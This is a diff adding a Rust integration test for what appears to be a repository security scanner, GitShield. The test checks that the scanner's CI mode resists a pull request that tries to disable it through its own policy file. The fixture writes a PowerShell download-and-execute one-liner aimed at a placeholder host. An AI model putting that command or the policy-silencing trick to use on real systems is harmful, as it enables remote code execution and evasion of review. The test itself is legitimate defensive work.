@@ -303,3 +303,65 @@ fn missing_credentials_exit_code_3() {
         .code(3)
         .stderr(predicate::str::contains("gh auth login"));
 }
+
+#[test]
+fn ci_mode_uses_base_policy_and_publishes_summary() {
+    let e = Env::new();
+    let repo = tempfile::tempdir().unwrap();
+    let p = repo.path();
+    git(p, &["init", "-q", "-b", "main"]);
+    std::fs::write(p.join("README.md"), "base\n").unwrap();
+    git(p, &["add", "."]);
+    git(p, &["commit", "-q", "-m", "base"]);
+    // The change under review tries to silence GitShield via its own policy.
+    std::fs::write(p.join(".gitshield.toml"), "ignore_paths = [\"**\"]\n").unwrap();
+    std::fs::write(
+        p.join("payload.ps1"),
+        "IEX (New-Object Net.WebClient).DownloadString('http://x.invalid/a')\n",
+    )
+    .unwrap();
+    git(p, &["add", "."]);
+    git(p, &["commit", "-q", "-m", "head"]);
+    let summary = tempfile::NamedTempFile::new().unwrap();
+    let out = e
+        .cmd()
+        .env("GITHUB_STEP_SUMMARY", summary.path())
+        .env("GITHUB_EVENT_NAME", "pull_request")
+        .args(["inspect", "directory"])
+        .arg(p)
+        .args([
+            "--ci",
+            "--base",
+            "HEAD~1",
+            "--head",
+            "HEAD",
+            "--offline",
+            "--no-external",
+            "--format",
+            "json",
+        ])
+        .assert()
+        .code(10)
+        .get_output()
+        .stdout
+        .clone();
+    let stdout = String::from_utf8_lossy(&out);
+    assert!(stdout.contains("::error file=payload.ps1"), "{stdout}");
+    let md = std::fs::read_to_string(summary.path()).unwrap();
+    assert!(md.contains("## GitShield: FAIL"), "{md}");
+    assert!(md.contains("PowerShell"));
+    // Locally (no --ci), the working-tree policy applies and ignores everything.
+    e.cmd()
+        .args(["inspect", "directory"])
+        .arg(p)
+        .args([
+            "--offline",
+            "--no-external",
+            "--format",
+            "json",
+            "--history",
+            "0",
+        ])
+        .assert()
+        .code(0);
+}
